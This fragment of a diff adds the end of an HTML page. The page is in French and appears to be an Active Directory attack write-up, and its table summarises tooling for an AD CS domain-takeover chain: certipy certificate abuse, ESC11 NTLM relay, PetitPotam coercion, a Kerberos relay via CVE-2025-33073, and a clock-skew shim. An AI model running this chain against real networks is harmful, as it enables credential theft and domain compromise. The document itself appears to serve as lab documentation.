+    <tr><td><code>certipy req -template User</code></td><td>Certificat <code>t.hall</code> (request ID 14/15) ; prouve que le CA ignore <code>-upn administrator</code>.</td></tr>
+    <tr><td><code>certipy auth -pfx ...</code></td><td>PKINIT + UnPAC → TGT et hash NT de <code>t.hall</code>.</td></tr>
+    <tr><td><code>certipy req -template Machine</code></td><td>Certificat <code>Machine</code> pour les comptes créés (<code>FAKE$</code>, <code>SYNTH$</code>) ; PKINIT de <code>SYNTH$</code>.</td></tr>
+    <tr><td><code>ntlmrelayx.py -rpc-mode ICPR</code></td><td>Relais NTLM vers l'ICPR de <code>PKI-CA</code> (ESC11), template <code>DomainController</code>.</td></tr>
+    <tr><td><code>PetitPotam.py -pipe efsr</code></td><td>Coercition de <code>DC01$</code> vers le listener SMB (DFSCoerce / printerbug en variantes).</td></tr>
+    <tr><td><code>krbrelayx.py</code> + <code>dnstool.py</code></td><td>Relais Kerberos / CVE-2025-33073 : nom DNS marshallé, ticket AES256, salt via PA-ETYPE-INFO2.</td></tr>
+    <tr><td><code>/tmp/faketime_shift.so</code></td><td>Shim d'horloge (<code>FAKETIME_OFFSET=25200</code>) pour le skew de ~7 h entre l'attaquant et le DC.</td></tr>
+  </table>
+
+  <hr>
+
+</div>
+</body>
+</html>
